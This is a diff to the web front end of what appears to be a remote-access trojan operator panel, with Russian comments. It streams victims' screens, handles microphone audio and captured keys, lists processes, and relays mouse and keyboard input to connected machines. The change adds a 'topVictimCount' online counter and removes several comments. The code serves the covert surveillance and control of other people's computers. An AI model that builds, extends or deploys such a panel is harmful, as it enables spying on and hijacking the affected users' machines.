@@ -115,8 +115,14 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
     <div class="nav-link" onclick="location.reload()">Обновить</div>
   </div>
   <div class="top-toolbar" style="margin-left:auto; display:flex; align-items:center; gap:12px;">
-    <!-- Убрали лишние надписи, оставили только логин для вида -->
-    <select class="top-dropdown" style="background:rgba(26,32,44,0.8); border:1px solid var(--border); color:#fff; padding:6px 10px; border-radius:6px; outline:none; opacity:0.5; pointer-events:none;"><option id="headerUsername">-</option></select>
+    
+    <!-- FPS и Онлайн сдвинуты вправо -->
+    <span class="fps-counter" id="fpsDisplay" style="color:var(--green); font-weight:bold; font-family:var(--font-mono); font-size:11px;">-- FPS</span>
+    <div class="stats" style="color:var(--gold); font-weight:bold; font-size:12px; display:flex; align-items:center; gap:6px; margin-left: 8px;">
+      <span id="topVictimCount">0</span> <span style="color:var(--text-muted);font-weight:400;font-size:11px;">онлайн</span>
+    </div>
+    
+    <select class="top-dropdown" style="display:none;"><option id="headerUsername">-</option></select>
   </div>
 </div>
 
@@ -572,7 +578,6 @@ var selectedProcPid = null;
 var lastFrameTime = 0, frameCount = 0, currentFps = 0;
 window.__micNextTime = 0;
 
-// Для управления мышью/клавой
 var controlCanvas = null;
 var controlCtx = null;
 var controlActive = false;
@@ -598,7 +603,6 @@ window.openWindow = function(name){
   if (name === 'keys') loadKeys();
   if (name === 'forum') loadForum();
   
-  // Если открыли управление ПК
   if (name === 'control') {
     controlCanvas = $('controlCanvas');
     if (controlCanvas && !controlCtx) {
@@ -785,7 +789,6 @@ function handleBin(ab){
   if (head.indexOf('SCREEN:') === 0) {
     var blob = new Blob([ab.slice(7)], {type:'image/jpeg'});
     
-    // Демка в основном окне
     var canvasEl = $('screenCanvas');
     var img = $('screenImg');
 
@@ -800,7 +803,6 @@ function handleBin(ab){
           var ns = $('noSignal'); if (ns) ns.style.display = 'none';
         }
         
-        // Демка в окне управления
         if (controlActive && controlCanvas) {
           if (controlCanvas.width !== bmp.width) { controlCanvas.width = bmp.width; controlCanvas.height = bmp.height; }
           controlCtx.drawImage(bmp, 0, 0);
@@ -1016,7 +1018,7 @@ function initControlListeners() {
     controlCanvas.addEventListener('mousedown', function(e) {
         if (!currentClient || !controlActive) return;
         e.preventDefault();
-        $('hiddenKeyboardInput').focus(); // Для клавиатуры
+        $('hiddenKeyboardInput').focus();
         var rect = controlCanvas.getBoundingClientRect();
         var x = Math.round((e.clientX - rect.left) / rect.width * controlCanvas.width);
         var y = Math.round((e.clientY - rect.top) / rect.height * controlCanvas.height);
